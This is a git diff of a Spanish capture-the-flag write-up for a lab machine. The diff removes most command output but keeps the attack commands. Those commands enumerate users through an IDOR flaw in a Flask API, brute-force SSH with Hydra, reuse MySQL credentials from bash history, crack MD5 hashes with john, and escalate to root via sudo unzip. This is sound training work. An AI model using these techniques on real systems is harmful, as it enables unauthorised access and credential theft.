@@ -54,53 +54,30 @@ Lo primero es ver qué puertos tiene abiertos el objetivo. Se lanza un escaneo a
 nmap -p- --open --min-rate 5000 -n -Pn 172.17.0.2 -oN puertos.txt
 ```
 
-```
-PORT      STATE SERVICE
-22/tcp    open  ssh
-12345/tcp open  netbus
-```
-
-Aparecen dos puertos. Se amplía la información con detección de servicio y scripts por defecto sobre ambos:
+Aparecen dos puertos abiertos: SSH y uno poco habitual, el 12345. Se amplía la información con detección de servicio y scripts por defecto sobre ambos:
 
 ```bash
 nmap -sC -sV -p22,12345 -n -Pn 172.17.0.2
 ```
 
-```
-22/tcp    open  ssh     OpenSSH 9.2p1 Debian 2+deb12u6 (protocol 2.0)
-12345/tcp open  http    Werkzeug httpd 2.2.2 (Python 3.11.2)
-|_http-title: Site doesn't have a title (application/json).
-|_http-server-header: Werkzeug/2.2.2 Python/3.11.2
-```
-
 ![Escaneo de puertos con nmap](screenshots/01-escaneo-puertos.png)
 
-El puerto 12345, pese al nombre que nmap le asigna (`netbus`), no tiene nada que ver con ese troyano clásico: el banner deja claro que detrás hay un servidor **Werkzeug**, es decir, una aplicación **Flask** en Python, y que responde en formato `application/json`. Todo apunta a una **API REST**.
+El puerto 12345, pese al nombre que nmap le asigna de forma genérica, no tiene nada que ver con ningún troyano clásico: el banner deja claro que detrás hay un servidor **Werkzeug**, es decir, una aplicación **Flask** en Python, y que responde en formato `application/json`. Todo apunta a una **API REST**.
 
 ---
 
 ## 3. Enumeración de la API
 
-Al pedir la raíz del servicio, la API contesta con un 404 cuyo cuerpo ya da una pista:
+Al pedir la raíz del servicio, la API contesta con un 404 cuyo cuerpo ya da una pista sobre qué hay detrás:
 
 ```bash
 curl -s -i http://172.17.0.2:12345/
 ```
 
-```
-HTTP/1.1 404 NOT FOUND
-Content-Type: application/json
-{ "message": "User not found" }
-```
-
-Ese mensaje de *"User not found"* indica que la aplicación trabaja con **usuarios**. Siguiendo el patrón típico de una API REST, se prueba el endpoint más obvio:
+El mensaje de error habla de *"usuario"*, así que, siguiendo el patrón típico de una API REST, se prueba el endpoint más obvio pidiendo un recurso por su identificador:
 
 ```bash
 curl -s http://172.17.0.2:12345/user/1
-```
-
-```json
-{"email":"alice@example.com","id":1,"username":"alice"}
 ```
 
 Ahí está el fallo: `/user/<id>` devuelve el objeto completo de **cualquier usuario**, sin comprobar en ningún momento si quien pregunta tiene permiso para verlo. No hay sesión, ni token, ni ninguna validación de propiedad sobre el recurso — es el libro de texto de **BOLA / IDOR**.
@@ -111,13 +88,6 @@ Si la API no distingue entre usuarios, basta con recorrer los identificadores un
 
 ```bash
 for i in $(seq 1 21); do curl -s http://172.17.0.2:12345/user/$i | jq -r '.username // .message'; done
-```
-
-```
-alice    bob     charlie   diana    edward   fiona   george   hannah
-ian      julia   kevin     laura    michael  nina    oscar    paula
-quinn    rachel  steven    tina     # 20 usuarios filtrados
-User not found     # id 21 ya no existe
 ```
 
 ![Descubrimiento del endpoint BOLA y volcado de usuarios](screenshots/02-descubrimiento-bola.png)
@@ -134,19 +104,10 @@ Con 20 posibles nombres de usuario en la mano, el siguiente paso lógico es prob
 hydra -L usuarios.txt -e s ssh://172.17.0.2
 ```
 
-```
-[22] host: 172.17.0.2   login: steven   password: steven
-```
-
-Y en efecto, uno de los veinte cae: **`steven:steven`**. Se entra por SSH con esas credenciales:
+Uno de los veinte cae. Se entra por SSH con las credenciales encontradas:
 
 ```bash
 ssh steven@172.17.0.2
-```
-
-```
-steven@bola:~$ id
-uid=1000(steven) gid=1000(steven) groups=1000(steven)
 ```
 
 ![Fuerza bruta con Hydra y acceso por SSH](screenshots/03-acceso-ssh.png)
@@ -161,47 +122,19 @@ Ya dentro como `steven`, toca mirar qué rastro ha dejado en el sistema. El hist
 cat ~/.bash_history
 ```
 
-```
-mysql -u steven -psteven
-sudo -l
-```
-
-El propio historial regala unas credenciales de MySQL. Se entra con ellas a la base de datos local:
+El historial regala unas credenciales de MySQL. Se entra con ellas a la base de datos local y se revisa qué guarda:
 
 ```bash
 mysql -u steven -psteven
 ```
 
-```sql
-use secretito;
-select * from usuarios;
-```
-
-```
-+----+-----------+-----------------------------------+
-| id | usuario   | password (MD5)                     |
-+----+-----------+-----------------------------------+
-|  1 | alice     | 8bdffaa69d328c1d4ae3aeadc97de223  |
-|  2 | bob       | d8578edf8458ce06fbc5bb76a58c5ca4  |
-|  3 | charlie   | e99a18c428cb38d5f260853678922e03  |
-|  4 | baluadmin | aa87ddc5b4c24406d26ddad771ef44b0  |
-|  5 | diana     | e10adc3949ba59abbe56e057f20f883e  |
-+----+-----------+-----------------------------------+
-```
-
-Entre los registros destaca **`baluadmin`**, un nombre que no apareció en el volcado de la API y que además existe como usuario real del sistema. Los hashes son **MD5 sin sal**, así que se intenta crackear el suyo:
+Entre los registros de la tabla de usuarios destaca un nombre que no apareció en el volcado de la API y que además existe como usuario real del sistema. Los hashes están en **MD5 sin sal**, así que se intenta crackear el suyo:
 
 ```bash
 john --format=raw-md5 --wordlist=rockyou.txt hash.txt
 ```
 
-```
-estrella       (baluadmin)
-```
-
 ![Credenciales en MySQL y hash crackeado](screenshots/04-base-datos-mysql.png)
-
-Resultado: **`baluadmin:estrella`**.
 
 ---
 
@@ -213,20 +146,10 @@ La contraseña recuperada de la base de datos funciona también para la cuenta d
 su baluadmin
 ```
 
-```
-baluadmin@bola:~$ id
-uid=1001(baluadmin) gid=1001(baluadmin) groups=1001(baluadmin)
-```
-
 Una vez dentro como `baluadmin`, lo primero es comprobar qué permisos de `sudo` tiene asignados:
 
 ```bash
 sudo -l
-```
-
-```
-User baluadmin may run the following commands on bola:
-    (ALL) NOPASSWD: /usr/bin/unzip
 ```
 
 ![Cambio a baluadmin y permisos de sudo](screenshots/05-sudo-baluadmin.png)
@@ -243,31 +166,17 @@ Con ese permiso de `sudo` sobre `unzip`, se buscan archivos comprimidos interesa
 find / -name '*.zip' 2>/dev/null
 ```
 
-```
-/secretitosecretazo.zip   (pertenece a root)
-```
-
-El archivo pertenece a `root` y `baluadmin` no puede leerlo directamente, pero sí puede **descomprimirlo a través de `sudo`**, momento en el que el proceso corre con privilegios de root:
+Aparece un zip que pertenece a `root`, y `baluadmin` no puede leerlo directamente, pero sí puede **descomprimirlo a través de `sudo`**, momento en el que el proceso corre con privilegios de root:
 
 ```bash
 sudo /usr/bin/unzip -o /secretitosecretazo.zip -d /tmp/loot
 cat /tmp/loot/sorpresitajiji.txt
 ```
 
-```
-root:pedazodepasswordchaval
-```
-
 Dentro del zip estaba, literalmente, la contraseña de `root`. Solo queda usarla:
 
 ```bash
 su root
-```
-
-```
-root@bola:~# id && hostname
-uid=0(root) gid=0(root) groups=0(root)
-bola
 ```
 
 ![Extracción del zip con sudo unzip y acceso final a root](screenshots/06-root-obtenido.png)
@@ -309,7 +218,6 @@ ssh steven@172.17.0.2
 # Post-explotación
 cat ~/.bash_history
 mysql -u steven -psteven
-# use secretito; select * from usuarios;
 john --format=raw-md5 --wordlist=rockyou.txt hash.txt
 
 # Movimiento lateral
@@ -321,7 +229,6 @@ find / -name '*.zip' 2>/dev/null
 sudo /usr/bin/unzip -o /secretitosecretazo.zip -d /tmp/loot
 cat /tmp/loot/sorpresitajiji.txt
 su root
-id && hostname
 ```
 
 ---
